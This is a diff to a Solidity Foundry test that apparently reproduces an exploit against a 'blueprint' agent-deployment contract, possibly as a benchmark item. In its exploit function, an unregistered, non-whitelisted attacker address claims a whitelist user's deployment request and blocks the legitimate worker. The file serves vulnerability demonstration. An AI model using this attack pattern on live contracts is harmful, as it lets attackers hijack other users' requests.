@@ -1,53 +1,80 @@
 // SPDX-License-Identifier: UNLICENSED
 pragma solidity ^0.8.26;
+
 import "./ExhibitHarness.sol";
+import "../MockERC721.sol";
 
 contract Exploit_149_L13_r1 is ExhibitHarness {
-    address constant VICTIM = address(0xB0B);
-    address constant ATTACKER = address(0xBAD);
-
-    function _createRequest(bytes32 pid) private returns (bytes32) {
-        vm.prank(VICTIM);
-        return blueprint.createAgentWithToken(
-            pid,
-            "proposal",
-            address(0),
-            "https://app.crestal.network",
-            address(mockToken)
-        );
-    }
+    MockERC721 private nft;
 
     function exploit() internal override {
-        _impact("token_decimals", 18);
-        _impact("cond_front_run", 1);
+        address victim1 = address(0xB0B1);
+        address victim2 = address(0xB0B2);
+        address attacker = address(0xBAD);
+        address legitWorker = address(0xC0FFEE);
 
-        blueprint.addPaymentAddress(address(mockToken));
+        nft = new MockERC721();
+        blueprint.setNFTContractAddress(address(nft));
 
-        vm.prank(workerAddress);
+        _whitelistWithNFT(victim1, 1);
+        _whitelistWithNFT(victim2, 2);
+
+        vm.prank(legitWorker);
         blueprint.setWorkerPublicKey(hex"1234");
 
-        bytes32 pid1 = bytes32(uint256(1));
-        bytes32 req1 = _createRequest(pid1);
+        bytes32 pid1 = keccak256("project-1");
+        bytes32 pid2 = keccak256("project-2");
 
-        bytes memory data1 = abi.encodeWithSignature(
-            "submitDeploymentRequest(bytes32,bytes32)", pid1, req1
+        bytes32 req1 = _createWhitelistRequest(victim1, pid1, 1);
+        bytes32 req2 = _createWhitelistRequest(victim2, pid2, 2);
+
+        // Before attack: a registered legitimate worker can claim a fresh request.
+        vm.prank(legitWorker);
+        bool okBefore = _probe(
+            "workerClaim",
+            address(blueprint),
+            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, pid1, req1)
         );
-        vm.prank(workerAddress);
-        bool okBefore = _probe("submitDeploymentRequest", address(blueprint), data1);
-        assertTrue(okBefore, "worker could not claim before attack");
+        assertTrue(okBefore, "legit worker could not claim before attack");
 
-        bytes32 pid2 = bytes32(uint256(2));
-        bytes32 req2 = _createRequest(pid2);
+        // Attacker is neither whitelisted nor a registered worker.
+        assertFalse(blueprint.isWhitelistUser(attacker), "attacker unexpectedly whitelisted");
+        assertEq(blueprint.getWorkerPublicKey(attacker).length, 0, "attacker unexpectedly registered");
 
-        vm.prank(ATTACKER);
-        bool accepted = blueprint.submitDeploymentRequest(pid2, req2);
-        assertTrue(accepted, "attacker claim failed");
-
-        bytes memory data2 = abi.encodeWithSignature(
-            "submitDeploymentRequest(bytes32,bytes32)", pid2, req2
+        // Attack: unregistered, non-whitelisted attacker claims the whitelist user's request.
+        vm.prank(attacker);
+        bool ok = _bypass(
+            "unregisteredWorkerClaimsWhitelistRequest",
+            address(blueprint),
+            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, pid2, req2)
         );
-        vm.prank(workerAddress);
-        bool okAfter = _probe("submitDeploymentRequest", address(blueprint), data2);
-        assertFalse(okAfter, "operation still works");
+        assertTrue(ok, "bypass failed");
+
+        (, address worker) = blueprint.requestDeploymentStatus(req2);
+        assertEq(worker, attacker, "attacker not assigned as worker");
+
+        // After attack: legitimate worker cannot claim the hijacked request.
+        vm.prank(legitWorker);
+        bool okAfter = _probe(
+            "workerClaim",
+            address(blueprint),
+            abi.encodeWithSelector(blueprint.submitDeploymentRequest.selector, pid2, req2)
+        );
+        assertFalse(okAfter, "legit worker claimed after attack");
+
+        _impact("token_decimals", 18);
+    }
+
+    function _whitelistWithNFT(address user, uint256 tokenId) private {
+        nft.mint(user, tokenId);
+        blueprint.addWhitelistAddress(user);
+    }
+
+    function _createWhitelistRequest(address user, bytes32 pid, uint256 tokenId)
+        private
+        returns (bytes32 req)
+    {
+        vm.prank(user);
+        req = blueprint.createAgentWithWhitelistUsers(pid, "proposal", address(0), "server", tokenId);
     }
 }
